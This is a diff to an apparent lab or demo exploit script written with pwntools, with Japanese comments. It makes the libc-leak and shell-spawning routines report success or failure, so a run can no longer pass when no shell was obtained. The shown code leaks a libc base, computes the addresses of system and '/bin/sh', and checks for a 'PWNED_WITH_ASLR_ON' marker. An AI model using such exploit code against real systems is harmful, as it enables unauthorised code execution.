@@ -57,7 +57,13 @@ def pop_shell():
     io.shutdown("send")
     out = io.recvall(timeout=3)
     body = out.split(b"\n", 1)[-1].decode(errors="replace").strip()
+    # 成否を返す。以前は何も返さず、呼び出し側が None を「成功」と扱っていたため、
+    # シェルが取れていなくても PASS し得た（レビューで発見）。
+    if "PWNED_WITH_ASLR_ON" not in out.decode(errors="replace"):
+        log.failure("期待した出力（PWNED_WITH_ASLR_ON）が出ていない")
+        return False
     log.success("ASLR 有効のまま起動した /bin/sh の出力:\n%s", body)
+    return True
 
 
 # ====================================================================
@@ -119,10 +125,11 @@ def leak_libc():
     p.kill()
     if base is None:
         log.error("リークに失敗しました")
-        return
+        return False
     log.success("libc base   = %#x  (page-aligned: %s)", base, base & 0xFFF == 0)
     log.info("→ system=%#x, /bin/sh=%#x",
              base + libc.sym["system"], base + next(libc.search(b"/bin/sh\x00")))
+    return True
 
 
 # ====================================================================
@@ -200,11 +207,10 @@ def main():
     # CLI から呼ばれるので引数は読まない（旧: 直接実行時に --leak/--nx を取っていた）
     args = ap.parse_args([])
     if args.leak:
-        leak_libc()
-    elif args.nx:
-        pop_shell_nx()
-    else:
-        pop_shell()
+        return leak_libc()
+    if args.nx:
+        return pop_shell_nx()
+    return pop_shell()
 
 
 def run() -> bool:
